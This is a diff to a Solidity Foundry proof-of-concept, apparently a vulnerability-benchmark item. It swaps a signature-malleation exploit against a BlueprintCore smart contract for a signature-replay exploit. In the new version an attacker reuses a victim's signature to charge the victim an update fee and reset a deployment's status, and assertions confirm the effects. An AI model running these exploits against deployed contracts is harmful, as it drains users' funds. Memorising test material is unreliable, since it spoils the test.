@@ -2,76 +2,87 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
+import "../src/BlueprintCore.sol";
 
 contract Exploit_112_L11_r1 is ExhibitHarness {
-    function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
-        _impact("cond_admin_action", 1);
+    uint256 private constant PK = 0xA11CE;
+    uint256 private constant UPDATE_COST = 100;
+    string private constant CONFIG = "base64Proposal";
+    string private constant SERVER = "app.crestal.network";
 
-        address alice = vm.addr(0xA11CE);
-        address bob = address(0xB0B);
-        address worker = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    address private alice;
+    address private bob;
+    address private worker;
+    bytes32 private pid;
+
+    function exploit() internal override {
+        alice = vm.addr(PK);
+        bob = address(0xB0B);
+        worker = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+        pid = keccak256("replay-project");
+
+        _setup();
+        (bytes32 requestID, bytes memory sig) = _createAgent();
+        _workerProof(requestID);
 
         _victim(alice);
         _attacker(bob);
-        _protocol(address(blueprint));
 
-        _setupPayment();
+        uint256 beforeBal = mockToken.balanceOf(alice);
 
-        bytes32 pid = projectId;
-        string memory config = "config1";
-        bytes32 reqId = _createAgent(alice, worker, pid, "proposal");
-        _submitProof(worker, pid, reqId, "proof1");
-
-        bytes memory mal = _malleate(_sign(pid, config));
         vm.prank(bob);
-        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), pid, reqId, config, mal);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), pid, requestID, CONFIG, sig
+        );
 
-        // If the malleated signature was accepted, status was reset to Pickup,
-        // so the worker can submit a proof again.
+        assertEq(
+            mockToken.balanceOf(alice),
+            beforeBal - UPDATE_COST,
+            "victim did not lose update fee"
+        );
+
+        (BlueprintCore.Status status, ) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(
+            uint256(status),
+            uint256(BlueprintCore.Status.Pickup),
+            "status not reset to Pickup"
+        );
+
         vm.prank(worker);
-        blueprint.submitProofOfDeployment(pid, reqId, "oldProof");
+        blueprint.submitProofOfDeployment(pid, requestID, "old-proof");
+        assertEq(
+            blueprint.getDeploymentProof(requestID),
+            "old-proof",
+            "old proof not resubmitted"
+        );
+
+        _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
     }
 
-    function _setupPayment() private {
+    function _setup() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
-    }
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), UPDATE_COST);
 
-    function _createAgent(address alice, address worker, bytes32 pid, string memory proposal)
-        private
-        returns (bytes32)
-    {
+        mockToken.mint(alice, 1000);
         vm.prank(alice);
-        return blueprint.createAgentWithToken(pid, proposal, worker, "server", address(mockToken));
+        mockToken.approve(address(blueprint), type(uint256).max);
     }
 
-    function _submitProof(address worker, bytes32 pid, bytes32 reqId, string memory proof) private {
+    function _createAgent() private returns (bytes32 requestID, bytes memory sig) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, CONFIG, SERVER);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
+        sig = abi.encodePacked(r, s, v);
+
+        vm.prank(alice);
+        requestID = blueprint.createAgentWithTokenWithSig(
+            pid, CONFIG, worker, SERVER, address(mockToken), sig
+        );
+    }
+
+    function _workerProof(bytes32 requestID) private {
         vm.prank(worker);
-        blueprint.submitProofOfDeployment(pid, reqId, proof);
-    }
-
-    function _sign(bytes32 pid, string memory config) private view returns (bytes memory) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, config, "app.crestal.network");
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
-        return abi.encodePacked(r, s, v);
-    }
-
-    function _malleate(bytes memory sig) private pure returns (bytes memory) {
-        require(sig.length == 65, "sig length");
-        bytes32 r;
-        bytes32 s;
-        uint8 v;
-        assembly {
-            r := mload(add(sig, 32))
-            s := mload(add(sig, 64))
-            v := byte(0, mload(add(sig, 96)))
-        }
-        uint256 n = 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEBAAEDCE6AF48A03BBFD25E8CD0364141;
-        uint256 s2 = n - uint256(s);
-        uint8 v2 = v == 27 ? 28 : 27;
-        return abi.encodePacked(r, bytes32(s2), v2);
+        blueprint.submitProofOfDeployment(pid, requestID, "proof1");
     }
 }
